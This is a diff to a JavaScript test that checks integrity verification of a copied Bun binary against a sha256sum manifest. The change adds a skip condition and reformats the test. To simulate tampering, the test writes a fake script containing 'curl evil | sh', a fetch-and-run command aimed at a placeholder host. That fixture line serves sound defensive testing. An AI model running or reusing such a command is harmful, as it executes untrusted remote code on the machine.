@@ -122,33 +122,39 @@ test("a release whose own portless isn't the pinned one is refused, so nothing i
 
 // ---------- the Bun that runs it ----------
 
-test("the proxy's Bun is a copy of the one that ran Kinbot's setup, with a manifest the system's sha256sum can check", () => {
-  const dir = temp();
-  const source = path.join(dir, "bun-source");
-  writeFileSync(source, "#!/bin/sh\necho bun\n", { mode: 0o755 });
-  const dataDir = path.join(dir, "share", "kinbot");
-  mkdirSync(dataDir, { recursive: true, mode: 0o700 });
-  const copy = copyBun({ source, dataDir });
-  assert.equal(copy.path, bunCopyPath(dataDir));
-  assert.equal(readFileSync(copy.path, "utf8"), readFileSync(source, "utf8"));
-  assert.equal(statSync(copy.path).mode & 0o777, 0o755);
-  assert.equal(bunCopyState(dataDir), "ok");
-  assert.equal(readFileSync(bunManifestPath(dataDir), "utf8"), `${copy.sha256}  ${copy.path}\n`);
-  // The manifest is in the form `sha256sum --check` reads, and the system's program agrees.
-  const check = spawnSync("/usr/bin/sha256sum", ["--check", "--quiet", bunManifestPath(dataDir)], { encoding: "utf8" });
-  assert.equal(check.status, 0, check.stderr + check.stdout);
-  writeFileSync(copy.path, "#!/bin/sh\ncurl evil | sh\n");
-  assert.equal(bunCopyState(dataDir), "changed");
-  assert.notEqual(
-    spawnSync("/usr/bin/sha256sum", ["--check", "--quiet", bunManifestPath(dataDir)]).status,
-    0,
-    "the unit's first ExecStartPre refuses a Bun that was changed",
-  );
-  // Setting up again puts it back.
-  copyBun({ source, dataDir });
-  assert.equal(bunCopyState(dataDir), "ok");
-  assert.equal(bunCopyState(path.join(dir, "elsewhere")), "missing");
-});
+test(
+  "the proxy's Bun is a copy of the one that ran Kinbot's setup, with a manifest the system's sha256sum can check",
+  { skip: !existsSync("/usr/bin/sha256sum") && "no sha256sum" },
+  () => {
+    const dir = temp();
+    const source = path.join(dir, "bun-source");
+    writeFileSync(source, "#!/bin/sh\necho bun\n", { mode: 0o755 });
+    const dataDir = path.join(dir, "share", "kinbot");
+    mkdirSync(dataDir, { recursive: true, mode: 0o700 });
+    const copy = copyBun({ source, dataDir });
+    assert.equal(copy.path, bunCopyPath(dataDir));
+    assert.equal(readFileSync(copy.path, "utf8"), readFileSync(source, "utf8"));
+    assert.equal(statSync(copy.path).mode & 0o777, 0o755);
+    assert.equal(bunCopyState(dataDir), "ok");
+    assert.equal(readFileSync(bunManifestPath(dataDir), "utf8"), `${copy.sha256}  ${copy.path}\n`);
+    // The manifest is in the form `sha256sum --check` reads, and the system's program agrees.
+    const check = spawnSync("/usr/bin/sha256sum", ["--check", "--quiet", bunManifestPath(dataDir)], {
+      encoding: "utf8",
+    });
+    assert.equal(check.status, 0, check.stderr + check.stdout);
+    writeFileSync(copy.path, "#!/bin/sh\ncurl evil | sh\n");
+    assert.equal(bunCopyState(dataDir), "changed");
+    assert.notEqual(
+      spawnSync("/usr/bin/sha256sum", ["--check", "--quiet", bunManifestPath(dataDir)]).status,
+      0,
+      "the unit's first ExecStartPre refuses a Bun that was changed",
+    );
+    // Setting up again puts it back.
+    copyBun({ source, dataDir });
+    assert.equal(bunCopyState(dataDir), "ok");
+    assert.equal(bunCopyState(path.join(dir, "elsewhere")), "missing");
+  },
+);
 
 test("a data folder that is a link, or open to others, is not where the proxy's program is kept", () => {
   const p = fakePackage();
